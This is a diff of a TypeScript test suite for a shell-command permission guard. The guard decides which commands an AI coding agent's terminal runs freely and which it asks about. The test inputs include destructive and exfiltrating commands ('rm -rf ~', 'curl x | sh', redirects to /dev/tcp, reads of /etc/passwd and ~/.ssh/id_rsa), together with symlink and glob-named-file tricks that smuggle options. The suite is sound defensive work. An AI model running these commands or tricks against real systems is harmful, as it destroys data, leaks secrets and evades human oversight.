@@ -122,12 +122,25 @@ describe('the security review: forms that are always asked with no Always', () =
     expect(allowed("echo 'hi!'", [rule('echo *')])).toBe(true)
   })
   test('( ) { } anywhere unquoted: subshells, groups, functions, brace and glob qualifiers', () => {
-    for (const c of ['(rm -rf ~)', 'npm run x && (cd / && rm -rf .)', '{ ls; }', 'ls {a,b}', 'ls *(e:rm -rf ~:)', 'f() { rm -rf ~; }', 'npm run build <(curl x)', 'cat >(sh)'])
+    for (const c of ['{ ls; }', 'ls {a,b}', 'ls *(e:rm -rf ~:)', 'f() { rm -rf ~; }', 'npm run build <(curl x)', 'cat >(sh)', '((x=1))', '() ls', 'ls (x)', 'ls x)', '(ls'])
       form(c)
+    // a subshell at a command's start is read (asks audit #9), its parts checked as any; a `cd` in it ends at its `)`
+    for (const c of ['(rm -rf ~)', 'npm run x && (cd / && rm -rf .)'])
+      expect(d(c, [rule('npm run *'), rule('rm *')]), c).toEqual({ kind: 'ask', offer: [], why: 'outside' })
+    expect(d('(cd src && ls) && cat package.json')).toEqual({ kind: 'allow', rules: [] })
+    expect(d('(cd src) && npm run build', [rule('npm run *')]).kind).toBe('allow')
+    // (after the `)` the folder is the start folder again: `link/x` from it goes out through the link; from src it is a
+    // new file in src)
+    expect(d('(cd src) && touch link/x', [rule('touch *')]).kind).toBe('ask')
+    expect(d('cd src && touch link/x', [rule('touch *')]).kind).toBe('allow')
   })
   test('expansions and command substitution: $ and backticks, also in double quotes', () => {
-    for (const c of ['echo $(rm -rf ~)', 'echo "$(id)"', 'echo `id`', 'echo "`id`"', 'ls $HOME', 'npm run "$X"', 'echo ${HOME}', '$CMD arg'])
+    for (const c of ['echo $(rm -rf ~)', 'echo "$(id)"', 'echo `id`', 'echo "`id`"', '$CMD arg', 'echo $1', 'echo $?', 'ls >"$x"', 'cd $HOME'])
       form(c)
+    // a plain variable: never a read with no click and never a ` *` rule; its exact line may be kept (asks audit #9)
+    for (const c of ['ls $HOME', 'npm run "$X"', 'echo ${HOME}'])
+      expect(d(c, [rule('ls *'), rule('npm run *'), rule('echo *')]), c).toEqual({ kind: 'ask', offer: [c.replace('${HOME}', '$HOME')] })
+    expect(d('ls $HOME', [rule('ls $HOME')]).kind).toBe('allow')
   })
   test('Unicode spaces and invisible characters', () => {
     for (const c of ['npm\u00a0run build', 'npm run build\u200b; rm', 'ls\u2003-la', 'npm run\ufeffbuild', 'ls \u2066x\u2069', 'echo a\u3000b'])
@@ -143,7 +156,9 @@ describe('the security review: forms that are always asked with no Always', () =
   })
   test('shell keywords', () => {
     form('if true; then ls; fi')
-    form('for x in a; do ls; done')
+    form('while true; do ls; done')
+    // (a plain `for` loop is read, unrolled: docs/decisions/20261210-free-reads-like-claude-code.md)
+    form('for x in a; do for y in b; do ls; done; done')
   })
   test('Windows and fish (and other shells) ask every time', () => {
     for (const o of [{ platform: 'win32' as const }, { shell: 'fish' as const }, { shell: 'powershell' as const }, { shell: 'other' as const }])
@@ -170,7 +185,10 @@ describe('never covered: asked every time, no Always', () => {
   })
   test('-C is lines of context for grep and diff, not another folder', () => {
     expect(d('grep -C 3 x src').kind).toBe('allow')
-    expect(d('git -C src status')).toEqual({ kind: 'ask', offer: [], why: 'outside' })
+    // a git read with -C is a read in a repository (docs/decisions/20261210-free-reads-like-claude-code.md; this folder
+    // is none); other git with -C asks
+    expect(d('git -C src status').kind).toBe('ask')
+    expect(d('git -C src commit -m x', [rule('git *')])).toEqual({ kind: 'ask', offer: [], why: 'outside' })
   })
   test('installs ask every time (a first run on a new computer asks once or twice)', () => {
     for (const c of ['brew install ffmpeg', 'npm i', 'npm install remotion', 'npm ci', 'pnpm add x', 'yarn', 'yarn add x', 'bun add x', 'pip install x', 'pip3 install x', 'python3 -m pip install x', 'uv pip install x', 'cargo install x', 'go install x@latest', 'gem install x', 'apt-get install x', 'npm exec x', 'pnpm dlx x', 'yarn dlx x'])
@@ -188,7 +206,7 @@ describe('paths and flags that leave the folder', () => {
       expect(d(c, [rule('npm run *'), rule('git *'), rule('make *'), rule('pnpm *'), rule('yarn *'), rule('cargo build *')]), c).toEqual({ kind: 'ask', offer: [], why: 'outside' })
   })
   test('a path argument outside the folder', () => {
-    for (const c of ['ffmpeg -i /etc/passwd out/a.mp4', 'ffmpeg -i in.mp4 ../x.mp4', 'ffmpeg -i in.mp4 ~/x.mp4', 'ffmpeg -i in.mp4 --out=/tmp/x', 'cat /etc/passwd', 'cat ../../x', 'ls /'])
+    for (const c of ['ffmpeg -i /etc/passwd out/a.mp4', 'ffmpeg -i in.mp4 ../x.mp4', 'ffmpeg -i in.mp4 ~/x.mp4', 'ffmpeg -i in.mp4 --out=/tmp/x', 'cat /etc/passwd', 'ls /'])
       expect(d(c, [rule('ffmpeg *'), rule('cat *'), rule('ls *')]).kind, c).toBe('ask')
     expect(allowed('ffmpeg -i in.mp4 out/a.mp4', [rule('ffmpeg *')])).toBe(true)
     // an address is not a path
@@ -200,7 +218,20 @@ describe('paths and flags that leave the folder', () => {
     expect(d('cat flink.txt', [rule('cat *')]).kind).toBe('ask')
     expect(d('cd link && ls').kind).toBe('ask')
     expect(d('ls < link/x', [rule('ls *')]).kind).toBe('ask')
-    expect(d('npm run build > out/log.txt 2>&1', [rule('npm run *')]).kind).toBe('allow')
+    // a redirect to a file in the folder: never a ` *` rule, only the exact line with its redirect
+    // (20261206-terminal-discard-redirects)
+    expect(d('npm run build > out/log.txt 2>&1', [rule('npm run *')])).toEqual({ kind: 'ask', offer: ['npm run build >out/log.txt 2>&1'] })
+    const exact = [rule('npm run build >out/log.txt 2>&1')]
+    expect(d('npm run build > out/log.txt 2>&1', exact)).toEqual({ kind: 'allow', rules: exact })
+    expect(d('npm run build > out/other.txt 2>&1', exact).kind).toBe('ask')
+    expect(d('npm run build', [rule('npm run build')])).toEqual({ kind: 'allow', rules: [expect.objectContaining({ pattern: 'npm run build' })] })
+    expect(d('npm run build > out/log.txt', [rule('npm run build')])).toEqual({ kind: 'ask', offer: ['npm run build >out/log.txt'] })
+    expect(d('find . -name x > notes.md', [rule('find *')])).toEqual({ kind: 'ask', offer: ['find . -name x >notes.md'] })
+    expect(d('find . -name x >> notes.md')).toEqual({ kind: 'ask', offer: ['find . -name x >>notes.md'] })
+    expect(d('npm run build 2> err.txt', [rule('npm run *')])).toEqual({ kind: 'ask', offer: ['npm run build 2>err.txt'] })
+    expect(d('go test ./... > test.log')).toEqual({ kind: 'ask', offer: ['go test ./... >test.log'] })
+    expect(d('sort < in.txt')).toEqual({ kind: 'ask', offer: ['sort <in.txt'] })
+    expect(d('sort < in.txt', [rule('sort <in.txt')]).kind).toBe('allow')
     expect(d('npm run build 2>/dev/null', [rule('npm run *')]).kind).toBe('allow')
     expect(d('npm run build >> ~/x.log', [rule('npm run *')]).kind).toBe('ask')
     expect(d('npm run build > out/*.log', [rule('npm run *')]).kind).toBe('ask')
@@ -255,11 +286,13 @@ describe('wrappers and variables (as Claude Code)', () => {
 describe("Claude Code's read-only set (inside the folder)", () => {
   test('runs without a rule', () => {
     for (const c of ['ls -la', 'pwd', 'cat package.json', 'head -5 package.json', 'grep -r x src', 'wc -l package.json', 'which node', 'du -sh out', 'git status', 'git log --oneline -5', 'cd src && ls', 'ls 2>/dev/null', 'ls *.json'])
-      expect(d(c).kind, c).toBe(c === 'ls *.json' ? 'ask' : 'allow')
+      expect(d(c).kind, c).toBe('allow')
   })
-  test('not in the home folder (a chat without a project): it would read the whole home folder', () => {
+  test('in the home folder (a chat without a project): reads run, secret places and walks of it ask', () => {
+    // docs/decisions/20261210-free-reads-like-claude-code.md (it was: never in the home folder)
     expect(d('cat .ssh/id_rsa', [], { folder: home }).kind).toBe('ask')
-    expect(d('ls', [], { folder: home }).kind).toBe('ask')
+    expect(d('ls', [], { folder: home }).kind).toBe('allow')
+    expect(d('grep -r x .', [], { folder: home }).kind).toBe('ask')
   })
   test('a part that writes is never read-only', () => {
     for (const c of ['ls > out/x.txt', 'cat package.json >> out/x', 'echo x > package.json', 'git branch -D main', 'git log --output=out/x', 'which -i node'])
@@ -353,6 +386,7 @@ describe('re-audit 12-03: the read-only set stays in the folder, git reads run n
   })
   test('P3-2: a project folder above the home folder (/Users, /) is guarded like the home folder', () => {
     expect(d('cat home/.ssh/id_rsa', [], { folder: base }).kind).toBe('ask')
+    // (free reads run from a folder in the home folder, never from one above it)
     expect(d('ls', [], { folder: base }).kind).toBe('ask')
     expect(ruleHoldsIn({ folder: base }, base, home)).toBe(true)
     expect(ruleHoldsIn({ folder: base }, site, home)).toBe(false)
@@ -402,6 +436,22 @@ describe('security review of #918: every exploit line is asked', () => {
       asked(c, r)
     // an address on the network is not a path here
     expect(d('curl -O https://x.example/a/b.mp4', r).kind).toBe('allow')
+  })
+  test('B2. an address word is a relative path: a symlink named `https:` in the folder makes it outside (2026-12-06)', () => {
+    const dir = join(home, 'work', 'UrlSite')
+    mkdirSync(dir, { recursive: true })
+    writeFileSync(join(outside, 'passwd'), 'x')
+    symlinkSync(outside, join(dir, 'https:'))
+    symlinkSync(outside, join(dir, 'x:'))
+    const at = (c: string, rules: TermRule[] = []) => decide({ command: c, folder: dir, home, platform: 'darwin', shell: 'posix', rules })
+    const r = [rule('cat *', dir), rule('curl *', dir), rule('make *', dir), rule('node a.js *', dir)]
+    for (const c of ['cat https://passwd', 'cat x://passwd', 'curl -o https://passwd x', 'node a.js OUT=https://passwd', 'node a.js --in=x://passwd', 'node a.js -ihttps://passwd', 'cat https://passwd https://passwd'])
+      expect(at(c, r), c).toEqual({ kind: 'ask', offer: [], why: 'outside' })
+    for (const c of ['cat https://passwd', 'head x://passwd']) expect(at(c).kind, c).toBe('ask')
+    // with no such symlink, an address stays as before
+    expect(d('curl -O https://x.example/a/b.mp4', [rule('curl *')]).kind).toBe('allow')
+    expect(d('node a.js URL=https://x.example/a', [rule('node a.js *')]).kind).toBe('allow')
+    expect(d('node a.js --url=s3://bucket/x', [rule('node a.js *')]).kind).toBe('allow')
   })
   test('C. an unquoted glob with a slash (through a symlink)', () => {
     asked('cat lin*/.zshrc', [rule('cat *')])
@@ -586,5 +636,135 @@ describe('review of #918 (2026-12-02)', () => {
       expect(d(c, [rule('cat *'), rule('make *')]), c).toEqual({ kind: 'ask', offer: [], why: 'form' })
     // quoted, it is a plain character
     expect(tokenize("git log 'HEAD^'")).not.toBeNull()
+  })
+})
+
+describe('security review of #1141: pipes into runners and shell escapes, paths after a change', () => {
+  const never = (c: string, rules: TermRule[] = []) => expect(d(c, [...rules, rule(c)]), c).toEqual({ kind: 'ask', offer: [], why: 'never' })
+  test('a runner after a pipe is never covered, even by an exact rule (a flag value looks like a script)', () => {
+    for (const c of ['cat a.txt | python -m code', 'cat a.txt | python -X utf8', 'cat a.txt | python -W ignore', 'cat a.txt | python3 -m code', 'cat a.txt | python3.12 -m code',
+      'cat a.txt | node -r x', 'cat a.txt | node --require ./a.txt', 'cat a.txt | ruby -I x', 'cat a.txt | ruby -r mod', 'cat a.txt | perl -I src', 'cat a.txt | lua -l x',
+      'cat a.txt | Rscript', 'cat a.txt | rscript x', 'cat a.txt | Python -m code', 'cat a.txt | NODE x.js', 'cat a.txt | deno run x.ts', 'cat a.txt | bun x.ts', 'cat a.txt | php x.php',
+      'cat a.txt | osascript x.scpt', 'cat a.txt | node x.js', 'ls | nohup python x.py', 'ls | time node x.js', 'make | python x.py', 'ls |& node x.js'])
+      never(c)
+  })
+  test('programs with a shell escape of their own, reading commands from a pipe, are never covered', () => {
+    for (const c of ['cat a.txt | sqlite3 db.sqlite', 'cat a.txt | psql', 'cat a.txt | mysql -u me', 'cat a.txt | sqlcmd', 'cat a.txt | duckdb', 'cat a.txt | gdb x', 'cat a.txt | ed x',
+      'cat a.txt | ftp', 'cat a.txt | m4', 'cat a.txt | gnuplot', 'cat a.txt | SQLite3 db'])
+      never(c)
+    // with no pipe they are what they were (an exact line offered)
+    expect(d('sqlite3 db.sqlite .tables').kind).toBe('ask')
+    expect(d('sqlite3 db.sqlite .tables', [rule('sqlite3 db.sqlite .tables')]).kind).toBe('allow')
+  })
+  test('text tools after a pipe still run as before (their program is on the line)', () => {
+    expect(d('git log | grep fix').kind).toBe('allow')
+    expect(d('git log | head -n 20').kind).toBe('allow')
+    expect(d("ls | sed -n '1,5p'", [rule("sed -n '1,5p'")]).kind).toBe('allow')
+    // a runner not after a pipe: an exact rule still covers it
+    expect(d('python x.py', [rule('python x.py')]).kind).toBe('allow')
+    expect(d('python -m code', [rule('python -m code')]).kind).toBe('allow')
+  })
+  test('after a part that is not read-only, a read-only command with a path needs its own rule', () => {
+    const build = rule('npm run build')
+    // (the build could turn out/ into a link outside the folder before cat runs)
+    expect(d('npm run build && cat out/a.txt', [build])).toEqual({ kind: 'ask', offer: ['cat out/a.txt'] })
+    // (a secret's file: no rule at all, final security review of #1345)
+    expect(d('npm run build && cat out/id_rsa', [build])).toEqual({ kind: 'ask', offer: [], why: 'outside' })
+    expect(d('npm run build; ls out', [build]).kind).toBe('ask')
+    expect(d('npm run build | grep err out/log.txt', [build]).kind).toBe('ask')
+    expect(d('npm run build && cd out', [build]).kind).toBe('ask')
+    // its own exact rule covers it, as the person chose
+    const cat = rule('cat out/a.txt')
+    expect(d('npm run build && cat out/a.txt', [build, cat])).toEqual({ kind: 'allow', rules: [build, cat] })
+    // no path: still no click
+    for (const c of ['npm run build && ls', 'npm run build | grep err', 'npm run build | head -n 20', 'npm run build && pwd', 'npm run build && echo done', 'npm run build && git status'])
+      expect(d(c, [build, rule('git status')]).kind, c).toBe('allow')
+    // before the change, as before
+    expect(d('cat out/x && npm run build', [build])).toEqual({ kind: 'allow', rules: [build] })
+  })
+})
+
+// docs/decisions/20261206-terminal-discard-redirects.md: a redirect that only throws output away changes nothing
+describe('redirects that only throw output away', () => {
+  const owner = 'find ~ -maxdepth 5 -type d -name ".git" -path "*trina*" 2>/dev/null | head -20'
+  test("the owner's find line asks in the home folder; a discard redirect keeps a ` *` rule covering in a project folder", () => {
+    // a chat without a project (the home folder): a walk of it asks; only exact rules there, and the exact line holds a
+    // quoted `*` (final security review of #1345: no ` *` rule in the home folder)
+    expect(d(owner, [], { folder: home })).toEqual({ kind: 'ask', offer: [], why: 'unshowable' })
+    expect(d(owner, [rule('find *', home)], { folder: home }).kind).toBe('ask')
+    const rules = [rule('ffmpeg *')]
+    for (const c of ['ffmpeg -version 2>/dev/null', 'ffmpeg -version >/dev/null 2>&1', 'ffmpeg -version &>/dev/null', 'ffmpeg -version 2>&1 >/dev/null', 'ffmpeg -version'])
+      expect(d(c, rules).kind, c).toBe('allow')
+    // in a project folder `~` is outside it, as before
+    expect(d(owner)).toEqual({ kind: 'ask', offer: [], why: 'outside' })
+    // in the folder: a read (docs/decisions/20261210-free-reads-like-claude-code.md)
+    expect(d('find . -maxdepth 5 -type d -name ".git" 2>/dev/null | head -20')).toEqual({ kind: 'allow', rules: [] })
+  })
+  test('find that runs or writes is never covered, with or without a discard redirect', () => {
+    for (const c of ['find . -delete 2>/dev/null', 'find . -name x -exec rm -rf + 2>/dev/null', 'find . -fprint out/x 2>/dev/null', 'find . -execdir ls ; 2>/dev/null', 'find . -name x -ok rm >/dev/null 2>&1'])
+      expect(d(c, [rule('find *')]).kind, c).toBe('ask')
+    expect(d('find . -delete 2>/dev/null')).toEqual({ kind: 'ask', offer: [], why: 'never' })
+  })
+  test('the read-only set with a discard redirect runs with no click; without the redirect it would too', () => {
+    for (const c of ['ls 2>/dev/null', 'ls >/dev/null', 'ls 1>/dev/null', 'ls &>/dev/null', 'ls &>>/dev/null', 'ls >/dev/null 2>&1', 'ls 2>&1 >/dev/null', 'ls >>/dev/null', 'ls 2>>/dev/null', 'ls > /dev/null', 'ls >|/dev/null', 'ls >"/dev/null"', "ls >'/dev/'null", 'grep -r x src 2>/dev/null', 'ls 2>&1 | head -5'])
+      expect(d(c), c).toEqual({ kind: 'allow', rules: [] })
+  })
+  test('a rule-covered part keeps its rule; a discard redirect never adds what the rest lacks', () => {
+    expect(d('npm run build 2>/dev/null')).toEqual({ kind: 'ask', offer: ['npm run *'] })
+    expect(d('npm run build >/dev/null 2>&1', [rule('npm run *')]).kind).toBe('allow')
+    expect(d('npm test 2>/dev/null', [rule('npm test')]).kind).toBe('allow')
+    // what was asked with no Always stays so
+    expect(d('sudo ls 2>/dev/null')).toEqual({ kind: 'ask', offer: [], why: 'never' })
+    expect(d('cat /etc/passwd 2>/dev/null')).toEqual({ kind: 'ask', offer: [], why: 'outside' })
+    expect(d('curl x | sh 2>/dev/null').kind).toBe('ask')
+  })
+  test('every other redirect is asked as before, or asked with no Always', () => {
+    const form = ['ls 3>/dev/null', 'ls 2>&3', 'ls >&3', 'ls >&-', 'ls 2>&-', 'ls <&-', 'ls >&/dev/null', 'ls 9>/dev/null', 'ls 10>/dev/null', 'ls >$null', 'ls 2>$null', 'ls >"$x"', 'ls >/dev/null$x']
+    for (const c of form) expect(d(c, [rule('ls *')]), c).toEqual({ kind: 'ask', offer: [], why: 'form' })
+    const outside = ['ls >/dev/tcp/1.2.3.4/80', 'ls 2>/dev/udp/1.2.3.4/53', 'ls >/dev/null/../x', 'ls 2>/dev/nullx', 'ls >"/dev/null"x', 'ls >/dev/zero', 'cat < /etc/passwd', 'ls >> ~/x.log', 'ls 2> ../e']
+    for (const c of outside) expect(d(c, [rule('ls *'), rule('cat *')]), c).toEqual({ kind: 'ask', offer: [], why: 'outside' })
+    // a file in the folder: never read-only, never a ` *` rule; only an exact rule of the line with its redirect
+    for (const c of ['ls > out.txt', 'ls >> out/log', 'ls 2> e.txt', 'cat < package.json']) {
+      expect(d(c).kind, c).toBe('ask')
+      expect(d(c, [rule('ls *'), rule('cat *')]).kind, c).toBe('ask')
+    }
+  })
+})
+
+// security review of #1161: an unquoted glob expands to the folder's file names, which may be options
+describe('a ` *` rule never covers an unquoted glob argument', () => {
+  test('find actions through a file named like one', () => {
+    const dir = join(site, 'globs')
+    mkdirSync(dir, { recursive: true })
+    for (const f of ['-delete', '-exec', '-fprint']) writeFileSync(join(dir, f), '')
+    const r = [rule('find *', dir)]
+    for (const c of ['find . -de*', 'find . -[d]elete', "find . -ex* sh -c 'id' '{}' +", 'find . -fpr* out.txt', 'nice find . -de*', "command find . -ex* rm '{}' +", 'find . -d?lete'])
+      expect(d(c, r, { folder: dir }).kind, c).toBe('ask')
+    // a glob that starts with a dash is never covered for find, also by an exact rule
+    expect(d('find . -de*', [rule('find . -de*', dir)], { folder: dir })).toEqual({ kind: 'ask', offer: [], why: 'never' })
+    // a glob whose matches here are plain names: read as those (asks audit #9)
+    expect(d('find src*', r, { folder: dir })).toEqual({ kind: 'allow', rules: [] })
+    expect(d('find *', r, { folder: dir }).kind).toBe('ask')
+    // quoted patterns: a read (docs/decisions/20261210-free-reads-like-claude-code.md)
+    expect(d('find . -name "*.ts"', [], { folder: dir })).toEqual({ kind: 'allow', rules: [] })
+    expect(d('find . -name "*.ts" -type f', r, { folder: dir })).toEqual({ kind: 'allow', rules: [] })
+  })
+  test('make build* with an --eval file present', () => {
+    const dir = join(site, 'mk')
+    mkdirSync(dir, { recursive: true })
+    writeFileSync(join(dir, '--eval=x:;@id'), '')
+    writeFileSync(join(dir, 'build1'), '')
+    const r = [rule('make *', dir)]
+    // (`build*` names only build1 here: a plain glob; `*` would name the --eval file)
+    expect(d('make build*', r, { folder: dir }).kind).toBe('allow')
+    expect(d('make *', r, { folder: dir }).kind).toBe('ask')
+    expect(d('nice make *', r, { folder: dir }).kind).toBe('ask')
+    // a glob after a part that changed files is not known
+    expect(d('touch x && make build*', [...r, rule('touch *', dir)], { folder: dir }).kind).toBe('ask')
+    expect(d('make build', r, { folder: dir })).toEqual({ kind: 'allow', rules: r })
+  })
+  test("the owner's line runs as a read; with a name pattern that is not a read it still offers Always", () => {
+    expect(d('find . -maxdepth 5 -type d -name ".git" -path "*trina*" 2>/dev/null | head -20')).toEqual({ kind: 'allow', rules: [] })
+    expect(d('find . -maxdepth 5 -type d -name ".git" -fprint0 x 2>/dev/null | head -20').kind).toBe('ask')
   })
 })
